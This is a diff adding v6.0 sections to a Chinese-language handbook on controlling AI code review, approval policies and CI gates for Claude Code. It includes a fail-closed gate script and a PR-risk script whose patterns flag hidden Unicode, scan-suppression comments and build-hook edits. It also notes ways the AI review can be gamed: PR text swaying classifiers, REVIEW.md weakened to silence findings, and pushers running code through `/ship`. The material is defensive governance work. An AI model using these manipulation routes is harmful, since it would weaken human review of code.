@@ -3906,6 +4701,120 @@ claude ultrareview 1234 --json       # CI 或腳本中執行雲端審查，成�
 ```
 
 > ⚠️ `ultrareview` 會把分支內容（含未提交的已追蹤檔案變更）上傳到雲端；**不適用 ZDR 或 HIPAA 配置的組織，也不支援 Bedrock／Vertex／Foundry**。機密專案請依資料分級決定是否允許。【官方】
+
+#### 15.3.2 v6.0 新增：本機 `/code-review` 的行為變更
+
+🆕 **v6.0 新增**（官方 `code-review-local` 頁與 changelog v2.1.328～352）。`/code-review` 這幾個月改變很大，舊的使用習慣會讓你**以為沒有問題**：
+
+| 變更 | 版本 | 容易誤判之處 |
+| --- | --- | --- |
+| 只回報 bug 與 CLAUDE.md 違規；清理建議移到 `/simplify` | 2.1.328 | 沒看到重構建議，不代表程式碼乾淨 |
+| 讀取 `origin` **預設分支**的 `REVIEW.md` | 2.1.333 | 在自己分支修改 `REVIEW.md` **不會**影響本次審查 |
+| Fable 與 Opus 5.5 以上，在 `max` 以外的等級預設隱藏 nit 與既有問題 | 2.1.339 | 「沒有發現」可能是「有發現但被隱藏」 |
+| 未標示嚴重度的發現就是 Important | 2.1.347 | 不要因為沒有標籤就當成小事 |
+| `--stack` 審查整串堆疊分支 | 2.1.352 | — |
+
+```text
+/code-review high --include-nits --include-pre-existing   # 要看完整結果時明確加上
+/code-review --max-findings 20                            # 控制回報數量
+```
+
+❌ 「`/code-review` 說沒有發現，可以合併。」
+
+✅ 「`/code-review high --include-pre-existing` 沒有 Important；另有 2 個既有問題已開 issue；L3、L4 仍照常進行。」
+
+> 🔍 **如何驗證 AI 審查真的有效**：每季準備一個**預埋已知缺陷**的 PR（例如移除一個授權檢查），執行審查看是否抓到。抓不到就表示等級、`REVIEW.md` 或模型設定需要調整。
+
+#### 15.3.3 v6.0 新增：Claude Ship 三個元件的定位與導入順序
+
+🆕 **v6.0 新增**（官方 `claude-ship`、`pr-steward`、`approvals` 頁）。【官方／**未實測**：需要 Team 或 Enterprise 組織】
+
+Claude Ship 是三個 GitHub PR 服務的合稱。它們分別對應四層管線的不同位置，**不能互相取代，也都不能取代 L4 人審**：
+
+| 元件 | 狀態（查證日） | 做什麼 | 對應層 | 最大的風險 |
+| --- | --- | --- | --- | --- |
+| **Code Review** | 正式版 | 留下發現，不擋合併 | L2 | 成本；把「沒有發現」當成核准 |
+| **PR Steward** | 公開 beta | 自動修 CI 失敗、衝突與審查意見並推送 | L1 的延伸 | 核准之後程式碼又被改動 |
+| **Claude Approvals** | 公開 beta | 依政策檔決定需要誰核准，可擋合併 | L4 的機制 | 政策寫錯，AI 核准取代人工核准 |
+
+**前提與限制**：僅限 Team 與 Enterprise；使用 ZDR、HIPAA 配置或 CMEK 的組織不可用；以 usage credits 計費，且**沒有預設支出上限**。
+
+**導入順序**【建議】——每一步都先觀察、後強制：
+
+1. **Code Review**：選 2–3 個 repo，觸發方式設 **Manual** 或 **Once after PR creation**（新 repo 的預設是每次 push 都審，最花錢），並先設定每月支出上限。
+2. **PR Steward**：先用 Manual，只在 PR 作者要求時啟動。
+3. **Claude Approvals**：先以 `mode: observe` 執行至少兩週，比對「它會怎麼決定」與「人實際怎麼決定」。
+4. 停用時順序相反：先移除 Approvals 的必要檢查，再停 PR Steward，最後停 Code Review。
+
+> 🚨 **啟用 PR Steward 前必須完成的三件事**：它設計上不會核准或合併，但那是靠指示約束，不是靠機制。(1) 分支規則要求人工核准；(2) 開啟「有新 commit 時撤銷舊核准」（`dismiss_stale_reviews`）；(3) Claude 的 GitHub App **不得**在 bypass 清單。
+>
+> 🔍 **如何驗證**：在測試 repo 先由人核准一個 PR，再讓 PR Steward 推送一個修正，原核准應**自動失效**。沒有失效就不能啟用。
+
+#### 15.3.4 v6.0 新增：Claude Approvals 政策檔——以及為什麼 `seats: 1` 不等於四眼原則
+
+🆕 **v6.0 新增**（官方 `approvals-policy`、`approvals-github-rules` 頁）。【官方／**未實測**】
+
+政策檔放在預設分支的 `.claude/approvals.yml`。PR 中對政策檔的修改，要合併後才生效，所以 PR 作者無法替自己放寬規則。
+
+❌ 看起來要求一人核准，實際上**作者自己就算一人**：
+
+```yaml
+version: 1
+rules:
+  - purpose: "每個變更需要一人核准"
+    paths: ["**"]
+    verdict: { claude: approves, seats: 1 }
+```
+
+✅ 排除作者、先觀察、敏感路徑加嚴：
+
+```yaml
+# .claude/approvals.yml
+version: 1
+mode: observe          # 觀察期結束、比對無誤後才刪除這一行
+rules:
+  - purpose: "一般變更需要一位作者以外的人核准，Claude 只留意見"
+    paths: ["**"]
+    nested: inherit
+    advisory: [claude/code_review]
+    verdict:
+      claude: comments
+      seats: [{ count: 1, from: [humans, "!pr/authors"] }]
+  - purpose: "agent 設定、CI 與資料庫變更需要兩位作者以外的人核准"
+    paths: ["**/.claude/**", ".github/workflows/**", "**/db/migration/**"]
+    nested: inherit
+    verdict:
+      claude: comments
+      seats: [{ count: 2, from: [humans, "!pr/authors"] }]
+```
+
+| 陷阱 | 說明 | 對策 |
+| --- | --- | --- |
+| 沒寫 `mode` | 預設是 `enforce`，合併後立刻生效 | 明確寫 `mode: observe` |
+| `claude: approves` | Claude 的核准會被 GitHub 計入 required approvals | 高風險路徑一律 `comments` |
+| 沒有規則涵蓋的檔案 | check 為 neutral，GitHub **視為通過** | 第一條規則用 `paths: ["**"]` |
+| 機器帳號 | 以一般使用者帳號運作的 bot 會被當成「人」 | `"!acme-ci"` 明確排除 |
+| 依分類器答案放行 | PR 文字可能影響分類器判斷 | 分類器只用來**加嚴**，不用來放寬 |
+| 子目錄政策檔 | 預設會覆蓋上層規則 | 紅線規則加 `nested: inherit` |
+
+> 🔍 **如何驗證**（在測試 repo 逐項執行並留下截圖）：(1) 作者自己核准 → 仍不足；(2) 新增一個沒人想到的路徑 → 仍有規則涵蓋；(3) PR 中把 `seats` 改成 0 → 該 PR 仍套用舊規則；(4) 以 `.github/workflows/` 的變更測試 → 需要兩人。
+
+#### 15.3.5 v6.0 新增：`/ship` 與 `/steward` 的治理風險
+
+🆕 **v6.0 新增**（官方 `commands` 頁，v2.1.333+）。`/ship` 在**你的本機 session** 中，以**你的身分**完成：commit → push → 開 PR → `/code-review` → 修正 → 持續看顧到合併（最長 7 天）。`/steward` 只做最後的看顧。兩者都被指示不得合併，且只能由人輸入指令啟動。
+
+| 治理問題 | 官方行為 | 你需要的控制 |
+| --- | --- | --- |
+| 會繞過 `git push` 的 ask 規則嗎？ | **會**。在終端機對 GitHub 執行時，本機 ask 規則或 managed Bash hook 不會攔下它的 commit 與 push | 遠端分支保護與 GitHub push protection |
+| 會檢查機密嗎？ | 只看**檔名**是否可疑，不看內容 | pre-commit 與 CI 的 gitleaks（第 14.6、16.5 節） |
+| 誰能影響它的行為？ | 能合併到基準分支、或能推送到你分支的人，都可能讓程式在**你的電腦上、以你的憑證**執行 | 只在信任所有寫入權限者的 repo 使用；公開 repo 不使用 |
+| 出事時算誰的？ | 所有動作都是使用者本人的帳號 | 使用規範寫明：輸入 `/ship` 等同本人推送 |
+
+❌ 把「本機 hook 已擋 push」當成主幹的唯一保護。
+
+✅ 假設本機的一切都可能被略過，**遠端規則必須能獨自守住主幹**。
+
+> 🔍 **如何驗證**：在測試 repo 的 feature 分支放一個**假的**、格式符合掃描規則的 token，執行 `/ship`。push 應被遠端 push protection 或 CI 擋下；如果只有本機工具會擋，就是還沒準備好開放這個指令。
 
 ### 15.4 風險分級審查【建議】
 
@@ -3959,6 +4868,8 @@ claude ultrareview 1234 --trust-workspace --json > ultrareview.json
 
 ⚠️ **v5.0 更正**：v4.0 第 21.1 節寫「Code Review 平均每次 US$15–25」。官方現行 `code-review-costs` 頁不再提供固定單價，成本隨**審查等級**與 PR 大小變動；請以 Admin settings 的 **Average cost** 欄（每個 repo 的平均成本）乘以每月 PR 數估算，「每次 push 都審查」的 repo 再乘以每個 PR 的平均 push 次數。
 
+> 📌 **v6.0 補充**：Code Review 與 PR Steward 的成本上限在 claude.ai 管理後台的 usage 設定頁調整。關閉 usage credits 之後，進行中的工作仍可能繼續執行並計費，因此**先設上限再啟用**，不要用「之後再關掉」當作成本控制。
+
 ### 15.5 用 REVIEW.md 校準 AI 審查【官方】
 
 GitHub Code Review 服務會讀取 repo 根目錄的 `REVIEW.md`（只用於審查）與 `CLAUDE.md`（違反時標為 Nit）。範例：
@@ -3982,9 +4893,84 @@ Important 僅限：邏輯錯誤、未限定租戶或擁有者的資料查詢（I
 - 行為主張需引用 `檔案:行號`，不得由命名推論
 ```
 
-> ⚠️ 本機的 `/code-review` 會遵守 CLAUDE.md，但**不讀 `REVIEW.md`**；`REVIEW.md` 只作用於託管的 Code Review 服務。【官方】
+> ⚠️ **v6.0 更正**：本機的 `/code-review` 自 v2.1.333 起**也會讀取** `REVIEW.md`（v5.0 寫「不讀」已過時），來源是 `origin` 預設分支最後一次 `git fetch` 的版本，不是你工作目錄中的檔案。修改 `REVIEW.md` 後，要合併到預設分支並重新 fetch 才會生效。【官方】
 
-若要以 Code Review 結果當作合併閘門，需自行在 CI 讀取 check run 輸出中的嚴重度統計（官方提供以 `gh api` 解析的方式），因為 check run 本身永遠是 neutral。
+若要以 Code Review 結果當作合併閘門，需自行在 CI 讀取 check run 輸出中的嚴重度統計，因為 check run 本身是 neutral。
+
+🆕 **v6.0 新增**：下面的腳本以 fail-closed 方式解析。最容易寫錯的地方是「讀不到統計」：那代表**沒有結論**，不是「零個發現」。
+
+```python
+#!/usr/bin/env python3
+"""review_gate.py：把 Claude Code Review 的 check run 轉成 CI 閘門（fail-closed）。
+
+用法：gh api repos/OWNER/REPO/check-runs/ID | python review_gate.py
+exit 0：沒有未處理的 Important；exit 1：有 Important，或沒有可信的審查結論。
+"""
+import json
+import re
+import sys
+
+for _stream in (sys.stdout, sys.stderr):
+    _stream.reconfigure(encoding="utf-8")
+
+
+def main():
+    run = json.loads(sys.stdin.buffer.read().decode("utf-8"))
+    output = run.get("output") or {}
+    title = output.get("title") or ""
+    if run.get("status") != "completed":
+        return "審查尚未完成"
+    if title.startswith("Code review not repeated"):
+        return "先前的 Important 仍未處理"
+    lines = (output.get("text") or "").rstrip().splitlines()
+    # 只採信最後一行：前面的內容可能包含 PR 作者可控制的檔名
+    match = re.fullmatch(r"<!-- bughunter-severity: (\{.*\}) -->", lines[-1]) if lines else None
+    if not match:
+        return "找不到嚴重度統計，視為沒有結論"
+    important = json.loads(match.group(1))["normal"]
+    return f"有 {important} 個 Important 發現" if important else ""
+
+
+if __name__ == "__main__":
+    try:
+        problem = main()
+    except Exception as exc:
+        problem = f"無法解析 check run：{exc}"
+    print(f"❌ {problem}" if problem else "✅ 沒有未處理的 Important 發現")
+    sys.exit(1 if problem else 0)
+```
+
+🧪 **v6.0 實測**（以自製的 check run JSON，9 個案例）：零個 Important → 通過；有 Important、缺少統計行、內容為空、審查未完成、標題為 `Code review not repeated`、統計行不在最後一行、JSON 損毀 → 全部擋下。
+
+#### 15.5.1 v6.0 新增：`REVIEW.md` 的信任規則與 eval-builder
+
+🆕 **v6.0 新增**（官方 `code-review-customize`、`eval-builder` 頁）。`REVIEW.md` 可以讓 AI 少報問題，所以它本身就是攻擊目標。託管服務因此設了限制：
+
+| 規則 | 意義 |
+| --- | --- |
+| 只從 base 或預設分支讀取，**不從 PR 讀** | PR 作者不能替自己關掉檢查 |
+| 分支必須**受保護**，才採納降低嚴重度、排除檔案、限制 Nit 數量等放寬規則 | 沒有分支保護時，你寫的 `Do not report` 可能無效 |
+| 根目錄檔案可用 `@review-security.md` 匯入其他檔案（一層） | 可依領域拆分並指定不同 CODEOWNERS |
+| 名稱為 `tests`、`vendor`、`generated` 等的資料夾會被略過 | 不要把規則放在這些目錄 |
+
+**怎麼知道改完 `REVIEW.md` 是變好還是變壞？** 不要憑感覺。`/eval-builder`（公開 beta，v2.1.346+）用你 repo 的歷史 PR 建立測試集，量測兩件事：
+
+| 指標 | 意義 | 改善方向 |
+| --- | --- | --- |
+| Recall | 已知的 bug 抓到幾成 | 越高越好 |
+| Noise | 誤報與低價值意見的多寡 | 越低越好 |
+
+正確的使用順序：
+
+1. 修改前先跑**兩次**，記錄兩次的差異——這是隨機波動的範圍。
+2. 只改**一條**規則，再跑一次。
+3. 改善幅度大於步驟 1 的波動，才算有效；否則不要合併。
+
+❌ 「加了規則後 Recall 從 60% 升到 65%，有效！」（兩次基準值分別是 57% 與 66%，這個差異沒有意義。）
+
+✅ 「基準兩次為 57%、66%；加入規則後兩次為 81%、84%，Noise 持平，建議合併。」
+
+> ⚠️ **限制**：需要以訂閱帳號登入（非 API key）、HIPAA 配置不可用、會消耗用量；它測的是**本機** `/code-review`，不能直接代表託管服務的表現。【官方／**未實測**】
 
 ### 15.6 人工審查 AI 產出的檢查清單【建議】
 
@@ -4002,6 +4988,143 @@ Important 僅限：邏輯錯誤、未限定租戶或擁有者的資料查詢（I
 | 靜默改變行為 | 「順便」修改了不相關的程式 | `git diff --stat`，逐檔確認是否在計畫內 |
 
 > 💡 **作者的最低標準**：作者必須能向 Reviewer 解釋每一行在做什麼、為什麼這樣寫。**無法解釋的程式碼不得送審。**
+
+#### 15.6.1 v6.0 新增：用腳本指出審查者最容易漏看的變更 🧪
+
+🆕 **v6.0 新增**。審查者的注意力會被 PR 標題「錨定」：標題寫「新增取消訂單 API」，就很少有人注意 `package.json` 多了一行 `postinstall`、某個測試少了一個斷言。OWASP 把這類**範圍外變更**列為 agent 開發最常見的審查失效。
+
+下列腳本不判斷好壞，只把**一定要由人逐項打勾**的項目列出來：
+
+```python
+#!/usr/bin/env python3
+"""check_pr_risk.py：找出 PR 中最容易被審查者忽略的變更，要求人工逐項確認。
+
+用法：python check_pr_risk.py origin/main
+exit 0：沒有需要特別確認的項目；exit 1：有項目需要人工確認；exit 2：執行錯誤。
+只指出「要看哪裡」，不判斷好壞；決定權在審查者。
+"""
+import re
+import subprocess
+import sys
+
+for _stream in (sys.stdout, sys.stderr):
+    _stream.reconfigure(encoding="utf-8")
+
+SENSITIVE = [
+    ("agent 指示與設定", r"(^|/)(CLAUDE(\.local)?\.md|AGENTS\.md|REVIEW\.md|\.mcp\.json|\.cursorrules)$|(^|/)\.claude/|"
+                        r"(^|/)\.github/copilot-instructions\.md$"),
+    ("CI/CD 定義", r"^\.github/workflows/|(^|/)\.gitlab-ci\.yml$|(^|/)Jenkinsfile$"),
+    ("建置與自動執行", r"(^|/)(Dockerfile[^/]*|docker-compose[^/]*\.ya?ml|Makefile|package\.json|pom\.xml|"
+                      r"build\.gradle(\.kts)?|setup\.py|pyproject\.toml)$"),
+    ("lockfile", r"(^|/)(package-lock\.json|pnpm-lock\.yaml|yarn\.lock|poetry\.lock|uv\.lock|go\.sum)$"),
+    ("安全掃描抑制檔", r"(^|/)(\.semgrepignore|\.gitleaksignore|\.trivyignore|dependency-check-suppressions\.xml)$"),
+]
+TEST_FILE = re.compile(r"(^|/)(tests?|__tests__)/|(Test|Tests|IT)\.java$|\.(test|spec)\.[jt]sx?$|(^|/)test_[^/]+\.py$")
+ASSERT = re.compile(r"\b(assert\w*|expect|verify)\s*\(|^\s*assert\s")
+SKIP = re.compile(r"@Disabled\b|@Ignore\b|\b(it|test|describe)\.skip\(|pytest\.mark\.skip")
+SUPPRESS = re.compile(r"nosemgrep|NOSONAR|gitleaks:allow|noqa: *S\d")
+HIDDEN = re.compile("[\u200b-\u200f\u202a-\u202e\u2060\u2066-\u2069\ufeff]")
+
+
+def git(*args):
+    return subprocess.run(["git", "-c", "core.quotepath=off", *args], check=True, capture_output=True).stdout.decode("utf-8", "replace")
+
+
+def main():
+    base = sys.argv[1]
+    span = f"{base}...HEAD"
+    findings = []
+    for line in git("diff", "--name-status", "--no-renames", span).splitlines():
+        status, path = line.split("\t", 1)
+        findings += [f"{label}：{path}（{status}）" for label, pat in SENSITIVE if re.search(pat, path)]
+        if TEST_FILE.search(path) and status == "D":
+            findings.append(f"測試檔被刪除：{path}")
+    path, added, removed = None, {}, {}
+    in_header = False
+    for line in git("diff", "-U0", "--no-renames", span).splitlines():
+        if line.startswith("diff --git "):
+            path, in_header = line.split(" b/", 1)[-1], True
+        elif line.startswith("@@"):
+            in_header = False
+        elif in_header or path is None:
+            continue
+        elif line.startswith("+"):
+            text = line[1:]
+            if TEST_FILE.search(path):
+                added[path] = added.get(path, 0) + len(ASSERT.findall(text))
+                if SKIP.search(text):
+                    findings.append(f"測試被略過：{path}")
+            if SUPPRESS.search(text):
+                findings.append(f"新增安全抑制註解：{path}")
+            if HIDDEN.search(text):
+                findings.append(f"含隱藏 Unicode 字元：{path}")
+        elif line.startswith("-") and TEST_FILE.search(path):
+            removed[path] = removed.get(path, 0) + len(ASSERT.findall(line[1:]))
+    for path, count in sorted(removed.items()):
+        if count > added.get(path, 0):
+            findings.append(f"斷言減少：{path}（{count} → {added.get(path, 0)}）")
+    for item in sorted(set(findings)):
+        print(f"- [ ] {item}")
+    if not findings:
+        print("沒有需要特別確認的項目")
+    return 1 if findings else 0
+
+
+if __name__ == "__main__":
+    try:
+        sys.exit(main())
+    except Exception as exc:
+        print(f"執行錯誤：{exc}", file=sys.stderr)
+        sys.exit(2)
+```
+
+在 CI 中執行，並由審查者確認後以 label 放行：
+
+```yaml
+name: pr-risk-checklist
+on:
+  pull_request:
+    types: [opened, synchronize, reopened, labeled, unlabeled]
+permissions:
+  contents: read
+jobs:
+  checklist:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - uses: actions/checkout@v7
+        with:
+          fetch-depth: 0
+          persist-credentials: false
+      - name: 從基準分支取得檢查腳本，避免 PR 修改檢查本身
+        env:
+          BASE_SHA: ${{ github.event.pull_request.base.sha }}
+        run: git show "$BASE_SHA:ci/check_pr_risk.py" > "$RUNNER_TEMP/check_pr_risk.py"
+      - name: 列出需要人工確認的變更
+        env:
+          BASE_SHA: ${{ github.event.pull_request.base.sha }}
+          CONFIRMED: ${{ contains(github.event.pull_request.labels.*.name, 'risk-reviewed') }}
+        run: |
+          set +e
+          python3 "$RUNNER_TEMP/check_pr_risk.py" "$BASE_SHA" | tee -a "$GITHUB_STEP_SUMMARY"
+          rc=${PIPESTATUS[0]}
+          if [ "$rc" -eq 1 ] && [ "$CONFIRMED" = "true" ]; then
+            echo "已由審查者確認"
+            exit 0
+          fi
+          exit "$rc"
+```
+
+🧪 **v6.0 實測**（17 個案例，每個案例建立臨時 git repo）：一般程式與文件修改、新增測試、加強斷言 → 不提示；修改 `CLAUDE.md`、`.claude/`、workflow、`package.json`、lockfile、刪除測試、減少斷言、`@Disabled`、`it.skip`、`nosemgrep`、雙向控制字元、含中文檔名的 PR → 全部正確提示；不存在的基準分支 → exit 2。
+
+| 腳本輸出 | 審查者要問的問題 |
+| --- | --- |
+| `斷言減少：OrderTest.java（5 → 3）` | 刪掉的兩個斷言原本保護什麼需求？ |
+| `測試檔被刪除：…` | 對應的需求取消了嗎？工單在哪裡？ |
+| `建置與自動執行：package.json（M）` | 新增的腳本會在誰的機器上、什麼時候執行？ |
+| `agent 指示與設定：CLAUDE.md（M）` | 這一行是收緊還是放寬？誰是負責人？ |
+
+> ⚠️ **限制**：腳本以文字樣式計數，斷言**數量不變但內容變弱**（`assertEquals` 改成 `assertNotNull`）抓不到，仍需人工閱讀既有測試的 diff，並搭配第 16.3 節的 mutation testing。
 
 ### 15.7 處理 AI 審查的誤報【建議】
 
@@ -4024,6 +5147,12 @@ Important 僅限：邏輯錯誤、未限定租戶或擁有者的資料查詢（I
 | Code Review 等級（v5.0） | 所有 repo 都用 Deep 或都用 Quick | 依第 15.4.1 節對應風險分級 | Admin settings 中各 repo 的等級 |
 | Code Review 成本（v5.0） | 以固定每次 US$15–25 編預算 | 以各 repo 的 Average cost × PR 數估算 | 月底對帳 CSV 匯出 |
 | ultrareview 腳本（v5.0） | `--trust-workspace 1234` | `claude ultrareview 1234 --trust-workspace` | `claude ultrareview --help` |
+| `/code-review` 結果（v6.0） | 「沒有發現」就當作通過 | 知道 nit 與既有問題預設隱藏；仍走 L3、L4 | 加 `--include-pre-existing` 重跑一次比較 |
+| `REVIEW.md` 修改（v6.0） | 在 PR 分支修改後立刻期待生效 | 合併到受保護的預設分支並 fetch | 改前後各跑兩次，與隨機波動比較 |
+| Code Review 閘門腳本（v6.0） | 讀不到嚴重度統計就當成 0 | 沒有統計＝沒有結論＝失敗 | 以缺少統計行的 JSON 測試，應 exit 1 |
+| Approvals 政策（v6.0） | `seats: 1` 以為是「另一個人」 | `from: [humans, "!pr/authors"]` | 作者自行核准，check 應仍未通過 |
+| PR Steward（v6.0） | 核准後仍可被推送新 commit 並合併 | 開啟 stale dismissal | 核准後推送，核准應失效 |
+| 範圍外變更（v6.0） | 只看 PR 標題提到的檔案 | 逐項處理 `check_pr_risk.py` 的清單 | 抽查 PR，每一項都有回覆 |
 
 ---
 
@@ -4132,6 +5261,49 @@ Maven（PIT）設定：
 
 並在 CI 中檢查 diff 是否新增 `nosemgrep`、`@SuppressWarnings("security")`、`// NOSONAR` 等抑制註解，有則要求 appsec 核准。
 
+#### 16.4.1 v6.0 新增：兩個官方安全 plugin 的定位、限制與驗證
+
+🆕 **v6.0 新增**（官方 `security-guidance`、`claude-security` 頁）。名稱相近，用途不同：
+
+| | security-guidance plugin | Claude Security plugin |
+| --- | --- | --- |
+| 時機 | 寫程式的**當下**：編輯時、回合結束、Claude 執行 commit 或 push 時 | **主動執行**的深度掃描：整個 repo、一段範圍或一個分支 |
+| 產出 | 提醒 Claude 修正 | 報告（`.md`、`.jsonl`、`.sarif`）與候選 patch |
+| 會阻擋嗎 | ❌ **不會** | ❌ 不會；patch 也不會自動套用 |
+| 涵蓋範圍 | 只看 Claude 做的變更；人在終端機自己 commit 的不涵蓋 | 你指定的範圍；報告會寫明沒看過什麼 |
+| 結果穩定性 | 樣式比對部分固定；模型審查會變動 | **不具決定性**，兩次結果可能不同 |
+| 主要相依 | Python 3 | Python 3.9+、Git；大型掃描會消耗大量 token |
+
+```text
+/plugin install security-guidance@claude-plugins-official
+/plugin install claude-security@claude-plugins-official
+```
+
+> 📌 導入前請依第 10.6 節評估：兩者都是 Anthropic 官方 marketplace 的 plugin，但都會在開發機執行 Python 程式，仍需列入公司核准清單。
+
+**與確定性工具的分工**——用一張表避免「裝了 AI 掃描就拿掉 SAST」：
+
+| 需求 | hook（第 8 章） | security-guidance | SAST／SCA／Secrets | Claude Security |
+| --- | --- | --- | --- | --- |
+| 擋下寫入金鑰 | ✅ 強制 | 提醒 | ✅ CI 強制 | — |
+| 已知弱點套件 | — | — | ✅ 強制 | 輔助說明 |
+| 商業邏輯的授權漏洞 | — | 部分 | ❌ 通常抓不到 | ✅ 擅長，需人工確認 |
+| 可作為 G3 閘門證據 | 部分 | ❌ | ✅ | ❌ 只能作為補充 |
+
+❌ 「Claude Security 掃描沒有 High，G3 通過。」
+
+✅ 「SAST、SCA、Secrets 全數通過（CI 連結）；另執行 Claude Security `high`，2 項發現已由 @appsec 判定：1 項修正、1 項誤報並附測試。」
+
+**處理一個 AI 安全發現的標準步驟**：
+
+1. 讀報告中的攻擊路徑，**自己**在程式碼中走一遍。
+2. 寫一個**會失敗的測試**重現它；重現不了就標為「待確認」，不要直接當誤報。
+3. 套用 patch（`git apply`）或自行修正，放在獨立 PR。
+4. 測試轉綠，且既有測試沒有被修改。
+5. 由**沒有參與修正**的人核准。
+
+> 🔍 **如何驗證工具值得信任**：拿一個**已知有漏洞且已修正**的歷史 commit，在修正前的版本執行掃描，看它是否找到。記錄命中率，每季重測。【官方功能／掃描**未實測**】
+
 ### 16.5 範例：PR 安全閘門 workflow 🧪
 
 ```yaml
@@ -4166,7 +5338,7 @@ jobs:
     steps:
       - uses: actions/checkout@v7
       - name: osv-scanner
-        uses: google/osv-scanner-action/osv-scanner-action@v2.6.0
+        uses: google/osv-scanner-action/osv-scanner-action@v2.8.1
         with:
           scan-args: |-
             --recursive
@@ -4190,7 +5362,7 @@ jobs:
 
 > ⚠️ gitleaks-action 用於 GitHub **組織**帳號時需要 `GITLEAKS_LICENSE`（可免費申請）；也可改為直接執行 gitleaks CLI。
 >
-> ⚠️ 上例的 action 版本號是查證日（2026-10-10）的最新版本，導入時請以各 action 的 release 頁為準並**釘選 commit SHA**（供應鏈最佳實務）。`suppression-guard` 為簡化示範，實務可改為「有 `appsec-approved` label 時略過」。
+> ⚠️ 上例的 action 版本號是查證日（v6.0：2026-12-24）的最新版本，導入時請以各 action 的 release 頁為準並**釘選 commit SHA**（供應鏈最佳實務）。`suppression-guard` 為簡化示範，實務可改為「有 `appsec-approved` label 時略過」。
 
 ### 16.6 範例：讓 Claude 分流 SCA 結果【建議】
 
@@ -4213,6 +5385,8 @@ jobs:
 | 安全發現處理 | 新增抑制規則或 `nosemgrep` | 修正，或由 appsec 核准例外 | 抑制檔受 deny 規則與 CI guard 保護 |
 | SCA 分流 | 「不受影響」但沒有證據 | 附呼叫點分析；人複核 | 抽查 1 項，自行 grep 相關 API |
 | CI workflow | action 未釘版本、權限過大 | 釘選 SHA、`permissions: contents: read` | actionlint；檢查 `permissions:` 區塊 |
+| AI 安全掃描（v6.0） | 以「沒有發現」作為 G3 證據 | 只作補充；閘門仍用 SAST／SCA／Secrets | G3 證據清單中每項都有 CI 連結 |
+| AI 產生的安全 patch（v6.0） | 直接 `git apply` 後合併 | 先有會失敗的重現測試，再套用 | PR 中看得到測試由紅轉綠 |
 
 ---
 
@@ -4274,12 +5448,17 @@ claude --bare -p "審查 origin/main...HEAD，列出所有 High 以上的安全�
 python3 - <<'PY'
 import json, sys
 out = json.load(open("result.json", encoding="utf-8"))
-findings = (out.get("structured_output") or {}).get("findings", [])
+structured = out.get("structured_output")
+if out.get("is_error") is not False or not isinstance(structured, dict) or "findings" not in structured:
+    sys.exit("❌ Claude 沒有產生有效的審查結果；這不是「沒有發現」")
+findings = structured["findings"]
 for f in findings:
     print(f"::warning file={f['file']},line={f.get('line', 1)}::[{f['severity']}] {f['issue']}")
 print(f"AI 安全審查：{len(findings)} 項 High 以上發現（供人審參考，不作為唯一閘門）")
 PY
 ```
+
+> ⚠️ **v6.0 更正**：v5.0 的寫法在缺少 `structured_output` 時會印出「0 項發現」並成功結束。官方說明 Claude 拒答或中途失敗時，**結果就是沒有這個欄位**，因此舊寫法會把「審查失敗」報成「審查通過」。新版先檢查 `is_error` 與欄位是否存在。🧪 5 個案例通過：空清單、有發現 → exit 0；缺欄位、`is_error: true`、缺 `is_error` → exit 1。
 
 > ⚠️ AI 的結構化結果適合「**標註**」到 PR 上給人看，不建議直接當成「擋合併」的唯一條件——誤報會讓團隊想關掉它，漏報會給人錯誤的安全感。閘門仍以 SAST／SCA 等確定性工具為主。
 
@@ -4338,6 +5517,15 @@ echo "✅ 執行成功，沒有權限拒絕"
 | 結束時會等待 Claude 啟動的背景工作，閒置 10 分鐘上限（`CLAUDE_CODE_PRINT_BG_WAIT_CEILING_MS`） | 在提示中禁止啟動常駐行程（dev server） |
 | 乾淨環境第一次執行會先取得帳號資料（2.1.325） | 第一次可能晚幾秒，逾時設定保留餘裕 |
 | JSON 輸出中的控制字元以 `\uXXXX` 跳脫（2.1.311） | 以 `jq` 解析即可，不要用 `grep` 比對原始字串 |
+
+🆕 **v6.0 補充**（官方 `headless` 頁，v2.1.357）：
+
+| 行為 | CI 的處理方式 |
+| --- | --- |
+| API 錯誤（登入失敗、限流）時，`subtype` 仍是 `success`，但 `is_error` 為 `true` | 兩個欄位都要檢查（上面的腳本已涵蓋） |
+| 背景工作引發下一輪時，`result` 只有**最後一輪**的文字 | 以 `jq -r '.earlier_results[]?, .result'` 取得完整回答（2.1.353+） |
+| `--bare` 未來會成為 `-p` 的預設 | 依賴 repo hooks 或 CLAUDE.md 的 job，現在就改為明確傳入設定 |
+| 沙箱預設隱藏憑證（2.1.341） | 需要 `aws` 或 SSH 簽章的步驟，移到 Claude 之外的獨立步驟 |
 
 ### 17.4 GitHub Actions：三個標準 workflow 🧪【官方】
 
@@ -4474,6 +5662,28 @@ jobs:
 
 排程模式的權限：純文字 `prompt` **沒有** shell 或 GitHub API 權限，必須以 `claude_args` 的 `--allowedTools` 授權；叫用 skill 時則可使用該 skill 的 `allowed-tools`。GitHub 只從預設分支執行排程，公開 repo 60 天沒有活動會停用排程——第 17.4.3 節的每週弱點分流應同時設監控，確認排程確實執行。
 
+#### 17.4.6 v6.0 新增：唯讀指令含 shell 語法時需要授權
+
+🆕 **v6.0 新增**。v2.1.347 起，Claude Code GitHub Action 與 SDK 中，**含 `$`、括號等 shell 語法的唯讀 Bash 指令**需要 allow 規則。沒有授權時指令被拒，但 job 仍可能顯示成功——審查少看了資料，卻沒有人知道。
+
+本手冊三個 workflow 的重查結果：
+
+| workflow | 是否受影響 | 處置 |
+| --- | --- | --- |
+| 17.4.1 互動模式 | 可能：使用者的要求不可預期 | 觀察 log 中被拒的指令，逐條評估後加入 allow |
+| 17.4.2 審查 skill | 可能：審查時常用 `grep "x$"` 之類的樣式 | 加入下列唯讀規則 |
+| 17.4.3 排程分流 | 影響小：已列出明確的 allow 規則 | 維持 |
+
+```yaml
+          claude_args: '--allowedTools "mcp__github_inline_comment__create_inline_comment,Bash(git diff *),Bash(git log *),Bash(grep *)"'
+```
+
+❌ 為了省事加入 `Bash(*)`——讓處理不可信 PR 內容的 agent 擁有任意指令能力。
+
+✅ 只加入 log 中實際被拒、且確認唯讀的指令。
+
+> 🔍 **如何驗證**：開啟 `show_full_output` 會把工具輸出寫進 log，公開 repo **不要使用**。較安全的做法是在私有測試 repo 跑一次，檢查結果 JSON 的 `permission_denials`。
+
 ### 17.5 GitLab CI/CD（Beta）🧪【官方】
 
 ```yaml
@@ -4525,7 +5735,9 @@ claude-review:
 
